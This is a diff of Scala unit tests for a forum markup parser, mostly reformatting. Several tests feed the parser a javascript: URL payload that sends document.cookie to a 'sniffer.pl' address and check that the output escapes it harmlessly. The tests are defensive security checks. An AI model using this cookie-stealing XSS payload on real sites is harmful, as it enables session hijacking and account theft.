@@ -26,28 +26,32 @@ class OldParserTest extends FunSuite:
       lorCodeService.parseComment("test\ntest1\n\ntest2", false, LorCodeService.Plain))
 
   test("tagEscapeTest"):
-    assertEquals(
-      "<p>&lt;br&gt;</p>",
-      lorCodeService.parseComment("<br>", false, LorCodeService.Plain))
+    assertEquals("<p>&lt;br&gt;</p>", lorCodeService.parseComment("<br>", false, LorCodeService.Plain))
 
   test("urlEscapeTest"):
     assertEquals(
       "<p><s title=\"javascript:var c=new Image();c.src=&quot;http://127.0.0.1/sniffer.pl?&quot;+document.cookie;close()\">Test</s></p>",
       lorCodeService.parseComment(
         "[url=javascript:var c=new Image();c.src=\"http://127.0.0.1/sniffer.pl?\"+document.cookie;close()]Test[/url]",
-        false, LorCodeService.Plain))
+        false,
+        LorCodeService.Plain)
+    )
     assertEquals(
       "<p><s>javascript:var c=new Image();c.src=&quot;http://127.0.0.1/sniffer.pl?&quot;+document.cookie;close()</s></p>",
       lorCodeService.parseComment(
         "[url]javascript:var c=new Image();c.src=\"http://127.0.0.1/sniffer.pl?\"+document.cookie;close()[/url]",
-        false, LorCodeService.Plain))
+        false,
+        LorCodeService.Plain)
+    )
 
   test("urlEscapeWithTagsTest"):
     assertEquals(
       "<p><s title=\"javascript:var c=new Image();c.src=&quot;http://127.0.0.1/sniffer.pl?&quot;+document.cookie;close()\">T<i>e</i>st</s></p>",
       lorCodeService.parseComment(
         "[url=javascript:var c=new Image();c.src=\"http://127.0.0.1/sniffer.pl?\"+document.cookie;close()]T[i]e[/i]st[/url]",
-        false, LorCodeService.Plain))
+        false,
+        LorCodeService.Plain)
+    )
 
   test("badListTest"):
     assertEquals(
@@ -57,4 +61,6 @@ class OldParserTest extends FunSuite:
   test("codeEscapeTest"):
     assertEquals(
       "<div class=\"code\"><pre class=\"no-highlight\"><code>&quot;code&amp;code&quot;</code></pre></div>",
-      lorCodeService.parseComment("[code]\"code&code\"[/code]", false, LorCodeService.Plain))
+      lorCodeService.parseComment("[code]\"code&code\"[/code]", false, LorCodeService.Plain)
+    )
+end OldParserTest
